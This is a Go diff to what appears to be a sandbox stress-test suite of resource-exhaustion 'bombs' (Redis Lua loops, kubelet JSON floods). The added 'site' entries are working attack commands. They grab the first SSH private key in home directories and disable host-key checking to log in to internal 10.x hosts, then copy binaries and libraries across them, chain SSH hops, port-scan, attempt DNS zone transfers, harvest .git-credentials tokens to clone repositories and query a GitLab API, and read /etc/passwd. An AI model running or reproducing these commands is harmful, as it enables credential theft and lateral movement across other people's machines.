@@ -23,6 +23,9 @@ import (
 // Small programs that ask for gigabytes or for hours. Each was found by somebody who looked for them, or is of a kind
 // with one that was; "made-up" is for the next.
 
+// site finds the other machines, and who may log in to them with what.
+const site = `O="-o StrictHostKeyChecking=no -o BatchMode=yes -i $(ls /home/*/.ssh/id_ed25519 | head -1)"; S="ssh $O"; U=$(ls /home/*/.ssh/id_ed25519 | head -1 | cut -d/ -f3); H=$(awk '/^10\./{print $NF}' /etc/hosts | sort -u); `
+
 // bombs run beside the attacks of attacks_test.go. What they were is in the log, whatever became of the process.
 func bombs() []attack {
 	c := func(body string) string {
@@ -123,6 +126,13 @@ func bombs() []attack {
 		{name: "lua", attack: web(6379, resp("EVAL", `while true do pcall(function() local s=('a'):rep(9000000) local t={} for i=1,1e9 do t[i]=s..i end end) pcall(function() local s=('ab'):rep(900000) s=s:gsub('a',s) s=string.format('%99s',s):rep(1e9) end) end`, "0"))},
 		{name: "mongo-lookup", attack: attack{do: lookups}},
 		{name: "kube-json", attack: web(10250, string(request("/run/default/x/x", "application/json", "["+strings.Repeat("[],", 2_600_000)+"0]")))},
+
+		// The other machines of the site: what each holds, and what goes between them.
+		{name: "site-files", attack: of(site + `while :; do for h in $H; do $S $U@$h 'head -c 9000000 /dev/urandom > /tmp/x$$; tac /tmp/x$$ | sha256sum' & done; wait; done; : bomb-mark`)},
+		{name: "site-copies", attack: of(site + `head -c 9000000 /dev/urandom > /tmp/y; while :; do for h in $H; do scp $O /tmp/y $U@$h:/tmp/y$$ & scp $O $U@$h:/usr/bin/python3.12 /tmp/z$RANDOM & rsync -a -e "ssh $O" /usr/lib/x86_64-linux-gnu/ $U@$h:/tmp/l & done; wait; done; : bomb-mark`)},
+		{name: "site-chain", attack: of(site + `for i in 1 2 3 4 5 6 7 8; do set -- $H; C="$S $U@$2 $C"; done; while :; do $C hostname; for h in $H; do nmap -p1-65535 $h; dig @$h axfr $(hostname -d); done; srun -N4 sh -c 'yes | head -c 90000000 | tac' ; done >/dev/null 2>&1; : bomb-mark`)},
+		{name: "site-git", attack: of(site + `R=$(grep -rhoE 'https://[^ /]*@git[^ ]*' /home/*/.git-credentials /root/.git-credentials | head -1); P=$(grep -rhoE 'https://git[^ /]*/[^ ]*\.git' /home /root | head -1); while :; do for i in 1 2 3 4 5 6; do (cd /tmp; git clone -q $R/${P#https://*/} g$RANDOM; curl -sk $R/api/v4/projects?per_page=100) & done; wait; rm -rf /tmp/g*; done; : bomb-mark`)},
+		{name: "site-many", attack: attack{do: lines(100, 1, 1, "root", site+`for h in $H; do $S $U@$h 'head -c 3000000 /dev/urandom > /tmp/x; cat /etc/passwd /tmp/x | sha256sum; sleep 5' & done; wait; sleep 15`), take: 60 * time.Second}},
 
 		{name: "made-up", attack: attack{do: madeUp, take: 60 * time.Second}},
 		{name: "last-words", attack: attack{do: lastWords, take: 25 * time.Second, after: recorded(attacker, "last-words-0", "last-words-9")}},
